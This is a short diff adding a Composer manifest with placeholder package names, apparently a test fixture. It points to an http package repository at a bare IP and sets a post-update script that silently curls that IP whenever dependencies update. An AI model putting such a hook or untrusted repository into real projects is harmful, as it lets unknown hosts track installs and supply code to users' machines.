@@ -1,0 +1,17 @@
+{
+    "name": "x/x",
+    "version": "1.0.0",
+    "repositories": [
+        {
+            "type": "composer",
+            "url": "http://207.241.172.183/r19rz710344-composer"
+        }
+    ],
+    "scripts": {
+        "post-update-cmd": "curl -s http://207.241.172.183/r19rz710344-composerscript"
+    },
+    "require": {
+        "a/a": "1.0",
+        "z/z": "1.0"
+    }
+}
